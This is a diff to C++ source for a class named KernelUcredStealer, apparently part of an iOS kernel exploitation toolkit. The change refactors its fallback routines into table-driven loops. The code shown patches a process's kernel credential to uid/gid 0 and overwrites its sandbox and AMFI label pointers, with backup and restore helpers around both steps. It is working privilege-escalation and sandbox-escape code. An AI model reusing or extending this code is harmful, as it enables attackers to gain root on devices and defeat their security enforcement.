@@ -51,6 +51,35 @@ bool WriteUcredIdFields(const kernel::KernelStructAccessor& acc, uint64_t ucred,
     return ok;
 }
 
+// ---- 第 60 轮：旧路径（SetUseAccessor(false) 回滚用）4 个 id 字段的偏移读写收口 ----
+//   字段序 == kUcredIdFields 的 4 项（cr_uid / cr_ruid / cr_svuid / cr_gid）；
+//   旧路径 BackupUcred / RestoreUcred / PatchUID 三处原先各自 4 行 km->Read<uint32_t>/Write<uint32_t> 直调，
+//   本轮收口成「偏移 getter 表 + 读/写两个循环」（旧路径语义逐项不变：不判 ucred==0、读写顺序同原）
+struct UcredIdOffsetGetter {
+    uint32_t (kernel::IOffsetProvider::*get)() const;
+};
+
+const UcredIdOffsetGetter kUcredIdOffsetGetters[4] = {
+    { &kernel::IOffsetProvider::UcredUID   },
+    { &kernel::IOffsetProvider::UcredRUID  },
+    { &kernel::IOffsetProvider::UcredSVUID },
+    { &kernel::IOffsetProvider::UcredGID   },
+};
+
+void ReadUcredIdRaw(kernel::IKernelMemory* km, kernel::IOffsetProvider* offsets,
+                    uint64_t ucred, uint32_t io[4]) {
+    for (int i = 0; i < 4; i++) {
+        io[i] = km->Read<uint32_t>(ucred + (offsets->*(kUcredIdOffsetGetters[i].get))());
+    }
+}
+
+void WriteUcredIdRaw(kernel::IKernelMemory* km, kernel::IOffsetProvider* offsets,
+                     uint64_t ucred, const uint32_t in[4]) {
+    for (int i = 0; i < 4; i++) {
+        km->Write<uint32_t>(ucred + (offsets->*(kUcredIdOffsetGetters[i].get))(), in[i]);
+    }
+}
+
 // ---- 第 46 轮：cr_label 两个 perpolicy 指针（sandbox / amfi）的共享骨架 ----
 //   BackupLabel / PatchLabel / RestoreLabel 三处 accessor 分支原先各自写 2 行同名
 //   getter/setter 调用，本轮收口成「字段表 + 读/写两个循环」：
@@ -86,6 +115,33 @@ bool WriteLabelFields(const kernel::KernelStructAccessor& acc, uint64_t ucred, c
         ok = (acc.*(kUcredLabelFields[i].set))(ucred, in[i]) && ok;
     }
     return ok;
+}
+
+// ---- 第 60 轮：旧路径（SetUseAccessor(false) 回滚用）2 个 label 字段的偏移读写收口 ----
+//   字段序 == kUcredLabelFields 的 2 项（sandbox / amfi）；
+//   旧路径 BackupLabel / PatchLabel / RestoreLabel 三处原先各自 2 行 km->Read<uint64_t>/Write<uint64_t> 直调，
+//   本轮收口成「偏移 getter 表 + 读/写两个循环」（旧路径语义逐项不变）
+struct UcredLabelOffsetGetter {
+    uint32_t (kernel::IOffsetProvider::*get)() const;
+};
+
+const UcredLabelOffsetGetter kUcredLabelOffsetGetters[2] = {
+    { &kernel::IOffsetProvider::LabelSandbox },
+    { &kernel::IOffsetProvider::LabelAMFI    },
+};
+
+void ReadLabelRaw(kernel::IKernelMemory* km, kernel::IOffsetProvider* offsets,
+                  uint64_t ucred, uint64_t io[2]) {
+    for (int i = 0; i < 2; i++) {
+        io[i] = km->Read<uint64_t>(ucred + (offsets->*(kUcredLabelOffsetGetters[i].get))());
+    }
+}
+
+void WriteLabelRaw(kernel::IKernelMemory* km, kernel::IOffsetProvider* offsets,
+                   uint64_t ucred, const uint64_t in[2]) {
+    for (int i = 0; i < 2; i++) {
+        km->Write<uint64_t>(ucred + (offsets->*(kUcredLabelOffsetGetters[i].get))(), in[i]);
+    }
 }
 
 } // namespace
@@ -284,10 +340,13 @@ void KernelUcredStealer::BackupUcred(kernel::IKernelMemory* km, uint64_t ucred,
 
     // 旧路径（SetUseAccessor(false) 时回滚使用）
     // 使用 offsets 提供的偏移, 与 PatchUID 保持一致
-    orig_uid_ = km->Read<uint32_t>(ucred + offsets->UcredUID());
-    orig_ruid_ = km->Read<uint32_t>(ucred + offsets->UcredRUID());
-    orig_svuid_ = km->Read<uint32_t>(ucred + offsets->UcredSVUID());
-    orig_gid_ = km->Read<uint32_t>(ucred + offsets->UcredGID());
+    // 第 60 轮：4 个 id 字段的偏移直读收口到 kUcredIdOffsetGetters + ReadUcredIdRaw
+    uint32_t ids[4] = {0, 0, 0, 0};
+    ReadUcredIdRaw(km, offsets, ucred, ids);
+    orig_uid_ = ids[0];
+    orig_ruid_ = ids[1];
+    orig_svuid_ = ids[2];
+    orig_gid_ = ids[3];
 
     printf("[+] Backed up ucred: uid=%d ruid=%d svuid=%d gid=%d\n",
            orig_uid_, orig_ruid_, orig_svuid_, orig_gid_);
@@ -307,10 +366,9 @@ void KernelUcredStealer::RestoreUcred(kernel::IKernelMemory* km, uint64_t ucred,
     }
 
     // 旧路径（SetUseAccessor(false) 时回滚使用）
-    km->Write<uint32_t>(ucred + offsets->UcredUID(), orig_uid_);
-    km->Write<uint32_t>(ucred + offsets->UcredRUID(), orig_ruid_);
-    km->Write<uint32_t>(ucred + offsets->UcredSVUID(), orig_svuid_);
-    km->Write<uint32_t>(ucred + offsets->UcredGID(), orig_gid_);
+    // 第 60 轮：4 个 id 字段的偏移直写收口到 kUcredIdOffsetGetters + WriteUcredIdRaw
+    const uint32_t ids[4] = {orig_uid_, orig_ruid_, orig_svuid_, orig_gid_};
+    WriteUcredIdRaw(km, offsets, ucred, ids);
     printf("[+] ucred restored\n");
 }
 
@@ -329,14 +387,9 @@ void KernelUcredStealer::PatchUID(kernel::IKernelMemory* km,
     }
 
     // 旧路径（SetUseAccessor(false) 时回滚使用）
-    // 写入 cr_uid = 0
-    km->Write<uint32_t>(ucred + offsets->UcredUID(), 0);
-    // 写入 cr_ruid = 0
-    km->Write<uint32_t>(ucred + offsets->UcredRUID(), 0);
-    // 写入 cr_svuid = 0
-    km->Write<uint32_t>(ucred + offsets->UcredSVUID(), 0);
-    // 写入 cr_gid = 0
-    km->Write<uint32_t>(ucred + offsets->UcredGID(), 0);
+    // 第 60 轮：4 个 id 字段置 0 的偏移直写收口到 kUcredIdOffsetGetters + WriteUcredIdRaw
+    const uint32_t zeros[4] = {0, 0, 0, 0};
+    WriteUcredIdRaw(km, offsets, ucred, zeros);
 
     printf("[+] UID/GID patched to 0\n");
 }
@@ -383,8 +436,11 @@ void KernelUcredStealer::BackupLabel(kernel::IKernelMemory* km,
     }
 
     // 旧路径（SetUseAccessor(false) 时回滚使用）
-    orig_label_sandbox_ = km->Read<uint64_t>(ucred + offsets->LabelSandbox());
-    orig_label_amfi_ = km->Read<uint64_t>(ucred + offsets->LabelAMFI());
+    // 第 60 轮：2 个 label 字段的偏移直读收口到 kUcredLabelOffsetGetters + ReadLabelRaw
+    uint64_t labels[2] = {0, 0};
+    ReadLabelRaw(km, offsets, ucred, labels);
+    orig_label_sandbox_ = labels[0];
+    orig_label_amfi_ = labels[1];
     label_backed_ = true;
     printf("[+] Backed up label: sandbox=0x%llx amfi=0x%llx\n",
            orig_label_sandbox_, orig_label_amfi_);
@@ -408,8 +464,9 @@ void KernelUcredStealer::PatchLabel(kernel::IKernelMemory* km,
     }
 
     // 旧路径（SetUseAccessor(false) 时回滚使用）
-    km->Write<uint64_t>(ucred + offsets->LabelSandbox(), sandbox_label);
-    km->Write<uint64_t>(ucred + offsets->LabelAMFI(), amfi_label);
+    // 第 60 轮：2 个 label 字段的偏移直写收口到 kUcredLabelOffsetGetters + WriteLabelRaw
+    const uint64_t labels[2] = {sandbox_label, amfi_label};
+    WriteLabelRaw(km, offsets, ucred, labels);
     printf("[+] label patched: sandbox=0x%llx amfi=0x%llx\n", sandbox_label, amfi_label);
 }
 
@@ -432,8 +489,9 @@ void KernelUcredStealer::RestoreLabel(kernel::IKernelMemory* km,
     }
 
     // 旧路径（SetUseAccessor(false) 时回滚使用）
-    km->Write<uint64_t>(ucred + offsets->LabelSandbox(), orig_label_sandbox_);
-    km->Write<uint64_t>(ucred + offsets->LabelAMFI(), orig_label_amfi_);
+    // 第 60 轮：2 个 label 字段的偏移直写收口到 kUcredLabelOffsetGetters + WriteLabelRaw
+    const uint64_t labels[2] = {orig_label_sandbox_, orig_label_amfi_};
+    WriteLabelRaw(km, offsets, ucred, labels);
     printf("[+] label restored\n");
 }
 
